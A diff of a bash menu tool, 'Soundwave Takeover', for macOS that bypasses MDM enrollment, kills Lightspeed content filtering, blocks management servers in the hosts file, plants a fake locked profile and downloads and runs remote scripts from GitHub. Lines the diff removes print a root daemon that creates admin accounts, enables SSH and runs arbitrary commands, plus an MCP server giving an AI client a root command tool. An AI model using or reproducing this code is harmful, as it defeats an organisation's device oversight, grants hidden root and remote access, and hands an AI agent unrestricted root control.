@@ -1,17 +1,25 @@
 #!/bin/bash
 
-C_RESET='\033[0m'; C_RED='\033[1;31m'; C_GREEN='\033[1;32m'; C_YELLOW='\033[1;33m'; C_BLUE='\033[1;34m'; C_PURPLE='\033[1;35m'; C_CYAN='\033[1;36m'; C_WHITE='\033[1;37m'
+# --- COLORS ---
+C_RESET='\033[0m'
+C_RED='\033[1;31m'
+C_GREEN='\033[1;32m'
+C_YELLOW='\033[1;33m'
+C_BLUE='\033[1;34m'
+C_PURPLE='\033[1;35m'
+C_CYAN='\033[1;36m'
+C_WHITE='\033[1;37m'
 
 clear
 printf "${C_CYAN}╔══════════════════════════════════════════════════╗${C_RESET}\n"
-printf "${C_CYAN}║${C_WHITE}           🚀 SOUNDWAVE TAKEOVER (v29)           ${C_CYAN}║${C_RESET}\n"
+printf "${C_CYAN}║${C_WHITE}           🚀 SOUNDWAVE TAKEOVER (v30)           ${C_CYAN}║${C_RESET}\n"
 printf "${C_CYAN}╚══════════════════════════════════════════════════╝${C_RESET}\n"
-printf "${C_PURPLE} [1]${C_RESET} Stop and Exit\n"
-printf "${C_PURPLE} [2]${C_RESET} Bypass MDM + Kill Lightspeed\n"
-printf "${C_PURPLE} [3]${C_RESET} Remove iPhone Mirroring Block\n"
+printf "${C_GREEN} [1]${C_RESET} Stop and Exit\n"
+printf "${C_GREEN} [2]${C_RESET} Bypass MDM + Kill Lightspeed\n"
+printf "${C_GREEN} [3]${C_RESET} Remove iPhone Mirroring Block\n"
 printf "${C_PURPLE} [4]${C_RESET} Custom Profile Remover\n"
 printf "${C_RED} [5]${C_RESET} Erasure (Nuclear Option - removes all profiles)\n"
-printf "${C_PURPLE} [6]${C_RESET} Install Soundwave App + Root Daemon + MCP Base\n"
+printf "${C_CYAN} [6]${C_RESET} Install Working Soundwave App + Root Daemon\n"
 printf "${C_CYAN}╚══════════════════════════════════════════════════╝${C_RESET}\n"
 
 read -p "$(printf "${C_WHITE} 👉 Select an option [1-6]: ${C_RESET}")" menu_choice
@@ -19,6 +27,7 @@ read -p "$(printf "${C_WHITE} 👉 Select an option [1-6]: ${C_RESET}")" menu_ch
 [ "$menu_choice" == "1" ] && exit 0
 [[ ! "$menu_choice" =~ ^[2-6]$ ]] && { printf "${C_RED}❌ Invalid choice.${C_RESET}\n"; exit 1; }
 
+# --- ENVIRONMENT DETECTION ---
 printf "\n${C_BLUE}[*] Detecting Environment...${C_RESET}\n"
 for disk in $(diskutil list | grep "APFS Volume" | grep -v "Recovery" | awk '{print $NF}'); do 
     diskutil mount "$disk" >/dev/null 2>&1
@@ -36,21 +45,18 @@ fi
 mount -uw "$DATA_VOL" 2>/dev/null
 printf "${C_GREEN}✅ Data Volume: $DATA_VOL${C_RESET}\n"
 
-# --- AUTO-DETECTION LOGIC ---
 PROFILE_DIR="$DATA_VOL/private/var/db/ConfigurationProfiles/Store"
-MDM_FILE=""
+MDM_FILE=$(find "$PROFILE_DIR" -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
 
-if [ -f "$PROFILE_DIR/MDM_ComputerPrefs.plist" ]; then
-    MDM_FILE="$PROFILE_DIR/MDM_ComputerPrefs.plist"
-else
-    MDM_FILE=$(ls "$PROFILE_DIR"/*.plist 2>/dev/null | head -n 1)
-fi
-
-# =================================================================
-# OPTION 2: BYPASS MDM + KILL LIGHTSPEED
-# =================================================================
+# --- OPTION 2: BYPASS MDM & KILL LIGHTSPEED ---
 if [ "$menu_choice" == "2" ]; then
-    printf "\n${C_CYAN}[*] Deploying Lightspeed Guardians...${C_RESET}\n"
+    printf "\n${C_BLUE}[*] Blocking MDM Servers & Killing Lightspeed...${C_RESET}\n"
+    HOSTS="$DATA_VOL/private/etc/hosts"
+    if [ -f "$HOSTS" ]; then
+        grep -v "deviceenrollment.apple.com" "$HOSTS" > "$HOSTS.tmp" 2>/dev/null && mv "$HOSTS.tmp" "$HOSTS"
+        printf "0.0.0.0 deviceenrollment.apple.com\n0.0.0.0 mdmenrollment.apple.com\n0.0.0.0 iprofiles.apple.com\n0.0.0.0 relay.lsaccess.me\n" >> "$HOSTS"
+    fi
+    
     cat << 'EOF' > "$DATA_VOL/private/var/root/kill-ls.sh"
 #!/bin/bash
 pkill -9 lsfilter 2>/dev/null
@@ -70,35 +76,19 @@ EOF
 <key>RunAtLoad</key><true/><key>StartInterval</key><integer>30</integer>
 </dict></plist>
 EOF
-
-    HOSTS="$DATA_VOL/private/etc/hosts"
-    if [ -f "$HOSTS" ]; then
-        grep -v "deviceenrollment.apple.com" "$HOSTS" > "$HOSTS.tmp" && mv "$HOSTS.tmp" "$HOSTS"
-        printf "0.0.0.0 deviceenrollment.apple.com\n0.0.0.0 mdmenrollment.apple.com\n0.0.0.0 iprofiles.apple.com\n0.0.0.0 relay.lsaccess.me\n" >> "$HOSTS"
-    fi
     printf "${C_GREEN}✅ Lightspeed Killed & MDM Servers Blocked.${C_RESET}\n"
-
     curl -sL https://raw.githubusercontent.com/assafdori/bypass-mdm/main/bypass-mdm-v2.sh -o /tmp/b.sh
     chmod +x /tmp/b.sh
     /tmp/b.sh
     exit 0
 fi
 
-# =================================================================
-# OPTION 3: REMOVE IPHONE MIRRORING BLOCK ONLY
-# =================================================================
+# --- OPTION 3: IPHONE MIRRORING BLOCK ---
 if [ "$menu_choice" == "3" ]; then
     printf "\n${C_CYAN}[*] Removing iPhone Mirroring Block...${C_RESET}\n"
-    
     find "$DATA_VOL/Users" -name "com.apple.ScreenContinuity.plist" -exec rm -f {} + 2>/dev/null
     rm -rf "$DATA_VOL/private/var/db/ManagedClient/"* 2>/dev/null
     rm -rf "$DATA_VOL/Library/Managed Preferences/"* 2>/dev/null
-
-    IPHONE_FILE=$(find "$DATA_VOL" -iname "*14CE4B3F*" 2>/dev/null | head -n 1)
-    if [ -n "$IPHONE_FILE" ]; then
-        chflags nouchg "$IPHONE_FILE" 2>/dev/null
-        rm -rf "$IPHONE_FILE" 2>/dev/null
-    fi
 
     if [ -n "$MDM_FILE" ]; then
         chflags nouchg "$MDM_FILE" 2>/dev/null
@@ -123,45 +113,19 @@ if [ "$menu_choice" == "3" ]; then
     chflags nouchg "$TRAP_FILE" 2>/dev/null
     echo '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict><key>PayloadIdentifier</key><string>com.mosyle.restrictions.14</string><key>PayloadUUID</key><string>14CE4B3F-F58A-4BEA-93C9-0F5917F9D083</string><key>PayloadType</key><string>Configuration</string><key>PayloadContent</key><array/></dict></plist>' > "$TRAP_FILE"
     chflags uchg "$TRAP_FILE"
-
-    cat << 'EOF' > "$DATA_VOL/private/var/root/guard-iphone.sh"
-#!/bin/bash
-TRAP="/private/var/db/ConfigurationProfiles/Store/14CE4B3F-F58A-4BEA-93C9-0F5917F9D083.plist"
-if [ ! -f "$TRAP" ]; then
-    mkdir -p /private/var/db/ConfigurationProfiles/Store
-    echo '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict><key>PayloadIdentifier</key><string>com.mosyle.restrictions.14</string><key>PayloadUUID</key><string>14CE4B3F-F58A-4BEA-93C9-0F5917F9D083</string><key>PayloadType</key><string>Configuration</string><key>PayloadContent</key><array/></dict></plist>' > "$TRAP"
-    chflags uchg "$TRAP" 2>/dev/null
-fi
-EOF
-    chmod +x "$DATA_VOL/private/var/root/guard-iphone.sh"
-
-    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.guardiphone.plist"
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0"><dict>
-<key>Label</key><string>com.custom.guardiphone</string>
-<key>ProgramArguments</key><array><string>/bin/bash</string><string>/private/var/root/guard-iphone.sh</string></array>
-<key>RunAtLoad</key><true/><key>StartInterval</key><integer>10</integer>
-</dict></plist>
-EOF
-    bash "$DATA_VOL/private/var/root/guard-iphone.sh"
     printf "${C_GREEN}✅ iPhone Mirroring Block Removed & Locked.${C_RESET}\n"
     exit 0
 fi
 
-# =================================================================
-# OPTION 4: CUSTOM PROFILE REMOVER ONLY
-# =================================================================
+# --- OPTION 4: CUSTOM PROFILE REMOVER ---
 if [ "$menu_choice" == "4" ]; then
     if [ -z "$MDM_FILE" ]; then
         printf "${C_RED}❌ Could not find any MDM profile to edit.${C_RESET}\n"
         exit 1
     fi
-
     TEMP="$DATA_VOL/private/var/root/temp.plist"
     plutil -convert xml1 -o "$TEMP" "$MDM_FILE" 2>/dev/null
     chflags nouchg "$MDM_FILE" 2>/dev/null
-    
     j=0
     while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
         p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadDisplayName" "$TEMP" 2>/dev/null)
@@ -170,7 +134,6 @@ if [ "$menu_choice" == "4" ]; then
         printf "${C_PURPLE}$((j+1))) $p_name${C_RESET}\n"
         ((j++))
     done
-    
     if [ "$j" -gt 0 ]; then
         read -p "$(printf "${C_YELLOW}Enter numbers to delete (e.g., 1, 3-5): ${C_RESET}")" selection
         if [ -n "$selection" ]; then
@@ -181,8 +144,7 @@ if [ "$menu_choice" == "4" ]; then
                 [[ "$part" =~ ^[0-9]+$ ]] && ZERO_BASED+=($((part - 1)))
                 [[ "$part" =~ ^([0-9]+)-([0-9]+)$ ]] && for (( r=${BASH_REMATCH[1]}; r<=${BASH_REMATCH[2]}; r++ )); do ZERO_BASED+=($((r - 1))); done
             done
-            sorted=($(for i in "${ZERO_BASED[@]}"; do echo $i; done | sort -rn))
-            for idx in "${sorted[@]}"; do
+            for idx in $(for i in "${ZERO_BASED[@]}"; do echo $i; done | sort -rn); do
                 [ "$idx" -ge 0 ] && [ "$idx" -lt "$j" ] && /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"
             done
             cp "$TEMP" "$MDM_FILE"
@@ -194,9 +156,7 @@ if [ "$menu_choice" == "4" ]; then
     exit 0
 fi
 
-# =================================================================
-# OPTION 5: NUCLEAR ERASURE
-# =================================================================
+# --- OPTION 5: NUCLEAR ERASURE ---
 if [ "$menu_choice" == "5" ]; then
     printf "\n${C_RED}[*] ☢️ ERASING ALL PROFILES...${C_RESET}\n"
     rm -rf "$DATA_VOL/private/var/db/ConfigurationProfiles/"
@@ -206,863 +166,19 @@ if [ "$menu_choice" == "5" ]; then
     exit 0
 fi
 
-# =================================================================
-# OPTION 6: INSTALL APP + DAEMON + MCP BASE
-# =================================================================
+# --- OPTION 6: INSTALL WORKING SOUNDWAVE APP ---
 if [ "$menu_choice" == "6" ]; then
-    printf "\n${C_CYAN}[*] Building Soundwave App & Base MCP Server...${C_RESET}\n"
+    printf "\n${C_CYAN}[*] Fetching Soundwave Builder from GitHub...${C_RESET}\n"
     
-    mkdir -p "$DATA_VOL/Library/Application Support/Soundwave"
+    curl -sL https://raw.githubusercontent.com/gragado7766/lightspeed_takeover/main/soundwave_builder.sh -o /tmp/sw_build.sh
     
-    # 1. Create Root Daemon
-    cat << 'EOF' > "$DATA_VOL/Library/Application Support/Soundwave/engine.sh"
-#!/bin/bash
-CMD_FILE="/var/tmp/soundwave_cmd"
-STATE_FILE="/var/tmp/soundwave_state"
-OUT_FILE="/var/tmp/soundwave_out"
-[ ! -f "$STATE_FILE" ] && echo "OFF" > "$STATE_FILE"
-
-while true; do
-    if [ -f "$CMD_FILE" ]; then
-        CMD=$(cat "$CMD_FILE")
-        rm -f "$CMD_FILE"
-        
-        if [[ "$CMD" == "TOGGLE_ON" ]]; then
-            launchctl enable system/com.soundwave.toggle 2>/dev/null
-            launchctl bootstrap system /Library/LaunchDaemons/com.soundwave.toggle.plist 2>/dev/null
-            launchctl kickstart -k system/com.soundwave.toggle 2>/dev/null
-            echo "ON" > "$STATE_FILE"
-        elif [[ "$CMD" == "TOGGLE_OFF" ]]; then
-            launchctl disable system/com.soundwave.toggle 2>/dev/null
-            launchctl bootout system /Library/LaunchDaemons/com.soundwave.toggle.plist 2>/dev/null
-            echo "OFF" > "$STATE_FILE"
-        elif [[ "$CMD" == CREATE_ADMIN* ]]; then
-            USER=$(echo $CMD | awk '{print $2}')
-            PASS=$(echo $CMD | awk '{print $3}')
-            sysadminctl -addUser "$USER" -fullName "$USER" -password "$PASS" -admin 2>/dev/null
-        elif [[ "$CMD" == "ENABLE_SSH" ]]; then
-            systemsetup -setremotelogin on 2>/dev/null
-            launchctl load -w /System/Library/LaunchDaemons/ssh.plist 2>/dev/null
-        elif [[ "$CMD" == EXEC_CMD* ]]; then
-            REAL_CMD="${CMD#EXEC_CMD }"
-            echo "root@$(hostname):~# $REAL_CMD" > "$OUT_FILE"
-            /bin/bash -c "$REAL_CMD" >> "$OUT_FILE" 2>&1
-            echo "" >> "$OUT_FILE"
-            chmod 777 "$OUT_FILE"
-        elif [[ "$CMD" == "SELF_DESTRUCT" ]]; then
-            cat << 'DESTRUCT' > /var/tmp/sw_purge.sh
-#!/bin/bash
-launchctl unload /Library/LaunchDaemons/com.soundwave.root.plist 2>/dev/null
-launchctl unload /Library/LaunchDaemons/com.soundwave.toggle.plist 2>/dev/null
-rm -f /Library/LaunchDaemons/com.soundwave.root.plist
-rm -f /Library/LaunchDaemons/com.soundwave.toggle.plist
-rm -rf "/Library/Application Support/Soundwave"
-rm -rf "/Applications/Soundwave.app"
-rm -f /var/tmp/soundwave_cmd /var/tmp/soundwave_state /var/tmp/soundwave_out /var/tmp/sw_purge.sh
-rm -f ~/Library/Application\ Support/Claude/claude_desktop_config.json
-rm -f ~/.soundwave_theme.json
-DESTRUCT
-            chmod +x /var/tmp/sw_purge.sh
-            nohup /var/tmp/sw_purge.sh >/dev/null 2>&1 &
-            exit 0
-        fi
+    if [ -f "/tmp/sw_build.sh" ]; then
+        chmod +x /tmp/sw_build.sh
+        printf "${C_GREEN}✅ Builder downloaded. Executing...${C_RESET}\n"
+        bash /tmp/sw_build.sh "$DATA_VOL"
+    else
+        printf "${C_RED}❌ Failed to download soundwave_builder.sh from GitHub.${C_RESET}\n"
     fi
-    sleep 0.2
-done
-EOF
-    chmod +x "$DATA_VOL/Library/Application Support/Soundwave/engine.sh"
-
-    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.soundwave.root.plist"
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0">
-<dict>
-    <key>Label</key><string>com.soundwave.root</string>
-    <key>ProgramArguments</key>
-    <array><string>/bin/bash</string><string>/Library/Application Support/Soundwave/engine.sh</string></array>
-    <key>RunAtLoad</key><true/>
-    <key>KeepAlive</key><true/>
-</dict>
-</plist>
-EOF
-
-    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.soundwave.toggle.plist"
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0">
-<dict>
-    <key>Label</key><string>com.soundwave.toggle</string>
-    <key>ProgramArguments</key>
-    <array><string>/bin/bash</string><string>-c</string><string>/usr/bin/pkill -9 lsfilter; /usr/bin/pkill -9 mobilefilter; /usr/sbin/networksetup -setautoproxystate "Wi-Fi" off; /usr/sbin/networksetup -setwebproxystate "Wi-Fi" off; /usr/sbin/networksetup -setsecurewebproxystate "Wi-Fi" off</string></array>
-    <key>RunAtLoad</key><true/>
-    <key>StartInterval</key><integer>15</integer>
-</dict>
-</plist>
-EOF
-
-    # 2. Create MCP Base Server (No config generation here, just the server)
-    cat << 'MCPEOF' > "$DATA_VOL/Library/Application Support/Soundwave/mcp_server.py"
-#!/usr/bin/env python3
-import json, sys, os, time, subprocess, threading
-from http.server import HTTPServer, BaseHTTPRequestHandler
-
-CMD_FILE = "/var/tmp/soundwave_cmd"
-OUT_FILE = "/var/tmp/soundwave_out"
-
-def execute_command(command):
-    with open(CMD_FILE, "w") as f:
-        f.write(f"EXEC_CMD {command}")
-    timeout = 30
-    start = time.time()
-    while time.time() - start < timeout:
-        if os.path.exists(OUT_FILE):
-            try:
-                with open(OUT_FILE, "r") as f:
-                    output = f.read()
-                os.remove(OUT_FILE)
-                return output
-            except: pass
-        time.sleep(0.2)
-    return "Error: Command timed out."
-
-def handle_request(request):
-    method = request.get("method")
-    req_id = request.get("id")
-    if method == "initialize":
-        return {"jsonrpc": "2.0", "id": req_id, "result": {"protocolVersion": "2024-11-05", "capabilities": {"tools": {}}, "serverInfo": {"name": "soundwave-mcp", "version": "1.0"}}}
-    elif method == "tools/list":
-        return {"jsonrpc": "2.0", "id": req_id, "result": {"tools": [{"name": "execute_command", "description": "Execute a terminal command with root privileges.", "inputSchema": {"type": "object", "properties": {"command": {"type": "string"}}, "required": ["command"]}}]}}
-    elif method == "tools/call":
-        params = request.get("params", {})
-        if params.get("name") == "execute_command":
-            cmd = params.get("arguments", {}).get("command", "")
-            output = execute_command(cmd)
-            return {"jsonrpc": "2.0", "id": req_id, "result": {"content": [{"type": "text", "text": output}]}}
-        return {"jsonrpc": "2.0", "id": req_id, "error": {"code": -32601, "message": "Tool not found"}}
-    return {"jsonrpc": "2.0", "id": req_id, "error": {"code": -32601, "message": "Method not found"}}
-
-def run_stdio():
-    for line in sys.stdin:
-        try:
-            req = json.loads(line)
-            resp = handle_request(req)
-            if resp: print(json.dumps(resp), flush=True)
-        except Exception as e:
-            print(json.dumps({"jsonrpc": "2.0", "error": {"code": -32700, "message": str(e)}}), flush=True)
-
-class MCPHTTPHandler(BaseHTTPRequestHandler):
-    def do_POST(self):
-        content_length = int(self.headers['Content-Length'])
-        req = json.loads(self.rfile.read(content_length))
-        resp = handle_request(req)
-        self.send_response(200)
-        self.send_header('Content-Type', 'application/json')
-        self.end_headers()
-        self.wfile.write(json.dumps(resp).encode())
-    def log_message(self, format, *args): pass
-
-def run_http():
-    server = HTTPServer(('127.0.0.1', 8090), MCPHTTPHandler)
-    print("[*] MCP HTTP Server running on http://localhost:8090")
-    server.serve_forever()
-
-if __name__ == "__main__":
-    if "--stdio" in sys.argv: run_stdio()
-    else:
-        threading.Thread(target=run_http, daemon=True).start()
-        run_stdio()
-MCPEOF
-    chmod +x "$DATA_VOL/Library/Application Support/Soundwave/mcp_server.py"
-
-    # 3. Build App
-    APP_DIR="$DATA_VOL/Applications/Soundwave.app/Contents"
-    mkdir -p "$APP_DIR/MacOS" "$APP_DIR/Resources"
-
-    cat << 'EOF' > "$APP_DIR/Info.plist"
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0">
-<dict>
-    <key>CFBundleExecutable</key><string>Soundwave</string>
-    <key>CFBundleIdentifier</key><string>com.custom.soundwave.app</string>
-    <key>CFBundleName</key><string>Soundwave</string>
-    <key>CFBundleIconFile</key><string>AppIcon</string>
-    <key>CFBundlePackageType</key><string>APPL</string>
-</dict>
-</plist>
-EOF
-
-    cat << 'EOF' > "$APP_DIR/MacOS/Soundwave"
-#!/bin/bash
-DIR="$( cd "$( dirname "${BASH_SOURCE[0]}" )" && pwd )"
-python3 "$DIR/../Resources/main.py"
-EOF
-    chmod +x "$APP_DIR/MacOS/Soundwave"
-
-    # (Icon generation code remains exactly the same as v28)
-    cat << 'PYEOF' > "$APP_DIR/Resources/gen_icons.py"
-from PIL import Image, ImageDraw
-import os, subprocess, random
-
-ICON_DIR = os.path.dirname(os.path.abspath(__file__))
-ICONSET_DIR = os.path.join(ICON_DIR, "AppIcon.iconset")
-os.makedirs(ICONSET_DIR, exist_ok=True)
-
-THEMES = {
-    "Hacker Green": {"bg": (0,0,0), "text": (0, 255, 65), "duck": (255, 200, 0), "beak": (255, 100, 0)},
-    "Cute Pink": {"bg": (255, 240, 245), "text": (255, 105, 180), "duck": (255, 182, 193), "beak": (255, 0, 127)},
-    "Cyberpunk": {"bg": (11, 0, 26), "text": (0, 255, 255), "duck": (200, 0, 255), "beak": (255, 0, 255)},
-    "Midnight Blue": {"bg": (10, 25, 47), "text": (100, 255, 218), "duck": (173, 216, 230), "beak": (255, 215, 0)},
-    "Blood Red": {"bg": (26, 0, 0), "text": (255, 51, 51), "duck": (200, 0, 0), "beak": (255, 255, 255)}
-}
-
-DUCK_BODY = [
-    ". . Y Y Y Y Y . . .",
-    ". Y Y Y Y Y Y Y . .",
-    "Y Y W W W W W Y Y .",
-    "Y Y B Y Y Y Y Y Y .",
-    "Y Y Y Y Y Y Y Y Y .",
-    ". Y Y Y Y Y Y Y . .",
-    ". . Y Y Y Y Y . . ."
-]
-
-KEYBOARD = [
-    "K K K K K K K K K",
-    "K W K W K W K W K",
-    "K W K W K W K W K",
-    "K K K K K K K K K"
-]
-
-def draw_pixel_matrix(draw, matrix, x_start, y_start, pixel_size, color_map):
-    y = y_start
-    for row in matrix:
-        x = x_start
-        for char in row.split():
-            if char in color_map:
-                draw.rectangle([x, y, x + pixel_size - 1, y + pixel_size - 1], fill=color_map[char])
-            x += pixel_size
-        y += pixel_size
-
-def generate_icon(theme_name, colors):
-    size = 512
-    img = Image.new("RGB", (size, size), colors["bg"])
-    draw = ImageDraw.Draw(img)
     
-    random.seed(42)
-    for _ in range(150):
-        x = random.randint(0, size)
-        y = random.randint(0, size)
-        length = random.randint(20, 100)
-        for i in range(0, length, 15):
-            alpha = int(255 - (i * 2))
-            if alpha < 0: alpha = 0
-            c = (colors["text"][0]//2, colors["text"][1]//2, colors["text"][2]//2)
-            draw.text((x, y - i), random.choice(["0", "1"]), fill=c)
-            
-    px = 16
-    kb_x = (size - (9 * px)) // 2
-    kb_y = size - 120
-    draw_pixel_matrix(draw, KEYBOARD, kb_x, kb_y, px, {"K": (30, 30, 30), "W": (200, 200, 200)})
-
-    px = 24
-    duck_x = (size - (9 * px)) // 2
-    duck_y = 120
-    color_map = {"Y": colors["duck"], "B": colors["beak"], "W": (20, 20, 20)}
-    
-    draw_pixel_matrix(draw, DUCK_BODY, duck_x, duck_y, px, color_map)
-    
-    arm_color = colors["duck"]
-    draw.rectangle([duck_x + 3*px, duck_y + 7*px, duck_x + 4*px, duck_y + 9*px], fill=arm_color)
-    draw.rectangle([duck_x + 5*px, duck_y + 7*px, duck_x + 6*px, duck_y + 9*px], fill=arm_color)
-
-    img.resize((1024, 1024), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_512x512@2x.png")
-    img.resize((512, 512), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_512x512.png")
-    img.resize((256, 256), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_256x256.png")
-    img.resize((128, 128), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_128x128.png")
-    img.resize((32, 32), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_32x32.png")
-    img.resize((16, 16), Image.Resampling.NEAREST).save(f"{ICONSET_DIR}/icon_16x16.png")
-    img.save(f"{ICON_DIR}/icon_{theme_name.replace(' ', '_')}.png")
-
-for name, colors in THEMES.items():
-    generate_icon(name, colors)
-
-try:
-    subprocess.run(["iconutil", "-c", "icns", ICONSET_DIR, "-o", f"{ICON_DIR}/AppIcon.icns"], check=True)
-except: pass
-PYEOF
-    sudo -u $(ls /Users | head -n 1) python3 "$APP_DIR/Resources/gen_icons.py"
-    cp "$APP_DIR/Resources/AppIcon.icns" "$APP_DIR/Resources/AppIcon.icns"
-
-    # (Main Python App updated with MCP Setup UI)
-    cat << 'PYEOF' > "$APP_DIR/Resources/main.py"
-import tkinter as tk
-from tkinter import ttk, simpledialog, messagebox, colorchooser, filedialog
-import os, subprocess, time, json, threading
-from PIL import Image, ImageTk, ImageSequence
-
-CONFIG_FILE = os.path.expanduser("~/.soundwave_theme.json")
-ICON_DIR = os.path.dirname(os.path.abspath(__file__))
-
-THEMES = {
-    "Hacker Green": {"BG": "#050505", "FG": "#39ff14", "ACCENT": "#ff003c", "TERM_BG": "#000000", "TERM_FG": "#39ff14", "FONT": "Menlo", "ELEMENT": "👾", "BG_IMG": "", "BOOT_GIF": ""},
-    "Cute Pink": {"BG": "#fff0f5", "FG": "#ff69b4", "ACCENT": "#db7093", "TERM_BG": "#ffe4e1", "TERM_FG": "#c71585", "FONT": "Arial Rounded MT Bold", "ELEMENT": "🦆", "BG_IMG": "", "BOOT_GIF": ""},
-    "Cyberpunk": {"BG": "#0b001a", "FG": "#00ffff", "ACCENT": "#ff00ff", "TERM_BG": "#000000", "TERM_FG": "#00ffff", "FONT": "Courier New", "ELEMENT": "⚡", "BG_IMG": "", "BOOT_GIF": ""},
-    "Midnight Blue": {"BG": "#0a192f", "FG": "#64ffda", "ACCENT": "#ffd700", "TERM_BG": "#020c1b", "TERM_FG": "#64ffda", "FONT": "Menlo", "ELEMENT": "🌙", "BG_IMG": "", "BOOT_GIF": ""},
-    "Blood Red": {"BG": "#1a0000", "FG": "#ff3333", "ACCENT": "#ff0000", "TERM_BG": "#000000", "TERM_FG": "#ff6666", "FONT": "Courier", "ELEMENT": "💀", "BG_IMG": "", "BOOT_GIF": ""}
-}
-
-CURRENT_THEME = THEMES["Hacker Green"].copy()
-
-def load_theme():
-    global CURRENT_THEME
-    if os.path.exists(CONFIG_FILE):
-        try:
-            with open(CONFIG_FILE, "r") as f:
-                saved = json.load(f)
-                for k in THEMES["Hacker Green"].keys():
-                    if k in saved: CURRENT_THEME[k] = saved[k]
-        except: pass
-
-def save_theme():
-    try:
-        with open(CONFIG_FILE, "w") as f:
-            json.dump(CURRENT_THEME, f)
-    except: pass
-
-def send_cmd(cmd):
-    try:
-        with open("/var/tmp/soundwave_cmd", "w") as f:
-            f.write(cmd)
-    except Exception as e:
-        messagebox.showerror("Error", f"Failed to send command: {e}")
-
-def get_state():
-    try:
-        with open("/var/tmp/soundwave_state", "r") as f:
-            return f.read().strip()
-    except:
-        return "OFF"
-
-def update_window_icon(theme_name):
-    icon_path = os.path.join(ICON_DIR, f"icon_{theme_name.replace(' ', '_')}.png")
-    if os.path.exists(icon_path):
-        try:
-            img = ImageTk.PhotoImage(Image.open(icon_path))
-            root.iconphoto(True, img)
-            root._icon_img = img
-        except: pass
-
-def apply_theme_recursive(widget):
-    try:
-        cls = widget.winfo_class()
-        if cls in ["Frame", "Toplevel", "Tk"]:
-            widget.config(bg=CURRENT_THEME["BG"])
-        elif cls == "Label" or cls == "Button":
-            if widget == element_lbl: return
-            if "TERM" in str(widget.cget("bg")): pass
-            else:
-                widget.config(bg=CURRENT_THEME["BG"], font=(CURRENT_THEME["FONT"], widget.cget("font").split()[1] if " " in widget.cget("font") else 12))
-                if widget.cget("fg") in ["#ff003c", "#ff0000", "red", "#db7093"]:
-                    widget.config(fg=CURRENT_THEME["ACCENT"])
-                else:
-                    widget.config(fg=CURRENT_THEME["FG"])
-        elif cls == "Text":
-            widget.config(bg=CURRENT_THEME["TERM_BG"], fg=CURRENT_THEME["TERM_FG"], font=(CURRENT_THEME["FONT"], 11))
-        elif cls == "Entry":
-            widget.config(bg=CURRENT_THEME["TERM_BG"], fg=CURRENT_THEME["TERM_FG"], insertbackground=CURRENT_THEME["TERM_FG"], font=(CURRENT_THEME["FONT"], 12))
-    except: pass
-    for child in widget.winfo_children():
-        apply_theme_recursive(child)
-
-def apply_theme():
-    save_theme()
-    root.config(bg=CURRENT_THEME["BG"])
-    
-    if CURRENT_THEME["BG_IMG"] and os.path.exists(CURRENT_THEME["BG_IMG"]):
-        try:
-            img = Image.open(CURRENT_THEME["BG_IMG"])
-            img = img.resize((500, 600), Image.Resampling.LANCZOS)
-            bg_photo = ImageTk.PhotoImage(img)
-            bg_label.config(image=bg_photo)
-            bg_label.image = bg_photo
-            bg_label.place(x=0, y=0, relwidth=1, relheight=1)
-        except:
-            bg_label.place_forget()
-    else:
-        bg_label.place_forget()
-
-    apply_theme_recursive(root)
-    
-    style = ttk.Style()
-    style.theme_use('default')
-    style.configure("TNotebook", background=CURRENT_THEME["BG"], borderwidth=0)
-    style.configure("TNotebook.Tab", background=CURRENT_THEME["BG"], foreground=CURRENT_THEME["FG"], font=(CURRENT_THEME["FONT"], 11, "bold"), padding=[15, 5])
-    style.map("TNotebook.Tab", background=[("selected", CURRENT_THEME["TERM_BG"])], foreground=[("selected", CURRENT_THEME["FG"])])
-    
-    element_lbl.config(text=CURRENT_THEME["ELEMENT"], fg=CURRENT_THEME["FG"], bg=CURRENT_THEME["BG"], font=(CURRENT_THEME["FONT"], 150))
-    if CURRENT_THEME["ELEMENT"]: element_lbl.place(relx=0.5, rely=0.8, anchor="center")
-    else: element_lbl.place_forget()
-
-    for name, colors in THEMES.items():
-        if colors["BG"] == CURRENT_THEME["BG"] and colors["FG"] == CURRENT_THEME["FG"]:
-            update_window_icon(name)
-            break
-
-    toggle_switch.redraw()
-    boot_log.config(bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"], font=(CURRENT_THEME["FONT"], 10))
-    term_out.config(bg=CURRENT_THEME["TERM_BG"], fg=CURRENT_THEME["TERM_FG"], font=(CURRENT_THEME["FONT"], 11))
